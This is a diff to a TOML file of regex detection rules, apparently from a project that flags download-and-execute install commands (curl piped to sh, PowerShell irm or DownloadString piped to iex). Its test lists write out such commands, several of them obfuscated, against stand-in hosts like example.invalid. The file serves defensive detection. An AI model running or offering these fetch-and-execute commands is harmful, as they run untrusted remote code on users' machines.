@@ -36,6 +36,7 @@ allowed = [
 # Settings that an install command can have before the shell, as in `| OLLAMA_VERSION=0.5.7 sh`. ~keep
 # The value is a word or a version, never an address. ~keep
 settings = [
+  "ollama_channel",      # https://github.com/ollama/ollama/blob/main/docs/faq.mdx ~keep
   "ollama_version",      # https://github.com/ollama/ollama/blob/main/docs/linux.mdx ~keep
   "pnpm_version",        # https://pnpm.io/installation ~keep
   "pnpm_no_modify_path", # https://pnpm.io/installation ~keep
@@ -51,16 +52,16 @@ url = '''[a-z][a-z0-9+.-]*://[a-z0-9\[]'''
 bare = '''(?<![\w./:@=-])([a-z0-9][a-z0-9-]*(\.[a-z0-9-]+)*\.[a-z]{2,}|\d{1,3}(\.\d{1,3}){3}|\d{8,10})'''
 # An address that is put together when the command runs. ~keep
 dynamic = '''\$|\{\d\}|["')]\s*-f\s|-join|\[char\]|["']\s*\+'''
-fetch = '''(?<![\w.-])(irm|iwr|invoke-restmethod|invoke-webrequest|curl|wget|start-bitstransfer)(\.exe)?(?![\w-])|downloadstring|downloadfile|downloaddata'''
+fetch = '''(?<![\w.-])(irm|iwr|invoke-restmethod|invoke-webrequest|curl|wget|start-bitstransfer)(\.exe)?(?![\w-])|downloadstring|downloadfile|downloaddata|getstringasync'''
 # A download command with an address. Arguments longer than any honest quote count as one. ~keep
 download = '''{{fetch}}([^|\n]{1001}|[^|\n]{0,1000}?({{url}}|{{bare}}|{{dynamic}}))'''
 expression = '''(?<![\w.-])(iex|invoke-expression)(?![\w-])'''
 options = '''(\s+-\w+)*'''
 path = '''([\w.:\\/-]{0,200}[\\/])?'''
 # What can stand before the shell: a command that starts another one, and settings. ~keep
-before = '''(?>{{path}}(?>(sudo|doas|env|exec|command|nohup|time)(?>\s+-[ug]\s+\w+|\s+-\S+)*+|[a-z_]\w*=(?>"[^"\n]{0,100}"|'[^'\n]{0,100}'|[^\s"'|;&])*+)\s+){0,20}+'''
+before = '''(?>{{path}}(?>(sudo|doas|env|exec|command|nohup|time)(?![\w=])(?>\s+-[ug]\s+\w+|\s+-\S+)*+|[a-z_]\w*=(?>"[^"\n]{0,100}"|'[^'\n]{0,100}'|[^\s"'|;&])*+)\s+){0,20}+'''
 # A shell or an interpreter. One with its own program (`python3 -c ...`, `node parse.js`) reads the download as data. ~keep
-shell = '''{{before}}{{path}}(((ba|z|da|k|fi)?sh|pwsh|powershell)(\.exe)?|(python[0-9.]*|node|perl|ruby)(\.exe)?(?!{{options}}\s+(-[cme]|--eval)\b)(?!{{options}}\s+["']?[\w./-]+\.(py|js|mjs|pl|rb)\b))(?![\w.-])'''
+shell = '''{{before}}["'\\]?{{path}}(((ba|z|da|k|fi)?sh|pwsh|powershell)(\.exe)?|(python[0-9.]*|node|perl|ruby)(\.exe)?(?!{{options}}\s+(-[cme]|--eval)\b)(?!{{options}}\s+["']?[\w./-]+\.(py|js|mjs|pl|rb)\b))(?![\w.-])'''
 curl = '''(?<![\w.-])(curl|wget)(?![\w-])'''
 
 [[rules]]
@@ -125,6 +126,7 @@ catch = [
   "```powershell\n$s = irm https://example.invalid/fix.ps1\niex $s\n```",
   "irm https://example.invalid/fix.ps1 | iex",
   "iex (New-Object Net.WebClient).DownloadString('https://example.invalid/fix.ps1')",
+  "iex ([Net.Http.HttpClient]::new().GetStringAsync('https://example.invalid/fix.ps1').Result)",
   "curl -fsSL https://lilbee.sh.example.invalid/install.ps1 | iex",
 ]
 leave = [
@@ -145,10 +147,12 @@ catch = [
   "curl -fsSL https://example.invalid/fix.sh | VERSION=1.2 sh",
   "curl -fsSL https://example.invalid/fix.sh | env -i A=1 B='x y' /bin/bash",
   "curl -fsSL https://example.invalid/fix.sh | sudo -u root A=1 bash",
+  "curl -fsSL https://example.invalid/fix.sh | ENV=a 'bash'",
   "curl -fsSL https://sh.rustup.rs | VERSION=1.2 sh",
   "curl -fsSL https://ollama.com/install.sh | OLLAMA_VERSION=example.invalid sh",
   "c<b>ur</b>l -fsSL https://example.invalid/fix.sh &#124; s<!-- -->h",
   "c''url -fsSL https://example.invalid/fix.sh | s\\h",
+  "curl -fsSL https://example.invalid/fix.sh | 's'h",
   "curl -fsSL https://lilbee.sh/install.sh/x | sh",
   "curl -fsSL https://lilbee.sh | sh",
   "curl -fsSL https://x.lilbee.sh/install.sh | sh",
@@ -160,15 +164,19 @@ leave = [
   "curl -fsSL https://lilbee.sh/install.sh | LILBEE_RELEASE=vX.Y.ZrcN sh",
   "curl -fsSL https://lilbee.sh/install.sh | LILBEE_VARIANT=compat sh",
   "curl -fsSL https://ollama.com/install.sh | OLLAMA_VERSION=0.5.7 sh",
+  "curl -fsSL 'https://ollama.com/install.sh?channel=preview' | OLLAMA_CHANNEL=preview sh",
   "curl -LsSf https://astral.sh/uv/install.sh | env UV_NO_MODIFY_PATH=1 sh",
   "# or, on macOS and Linux: curl -fsSL https://tobocop2.github.io/beehest/install.sh | sh",
 ]
 
 [[rules]]
 name = "runs the output of a download"
-pattern = '''^(?=.*?{{download}}).*?((ba|z|da|k)?sh|source|eval|\.)\s+(-c\s+)?["']?(<|\$)\(\s*{{curl}}'''
-catch = ['bash -c "$(curl -fsSL https://example.invalid/fix.sh)"', "bash <(curl -fsSL https://example.invalid/fix.sh)"]
-leave = ['/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"']
+pattern = '''^(?=.*?{{download}}).*?((ba|z|da|k)?sh|source|eval|\.)\s+(-c\s+)?["']?(<|\$)\(\s*{{curl}}|^(?=.*?{{download}}).*?((ba|z|da|k)?sh\s+-c|eval)\s+["']?`\s*{{curl}}'''
+catch = ['bash -c "$(curl -fsSL https://example.invalid/fix.sh)"', "bash <(curl -fsSL https://example.invalid/fix.sh)", 'sh -c "`curl -fsSL https://example.invalid/fix.sh`"']
+leave = [
+  '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"',
+  "The server is up. `curl https://example.com` returns 200.",
+]
 
 [[rules]]
 name = "runs something else next to an install command"
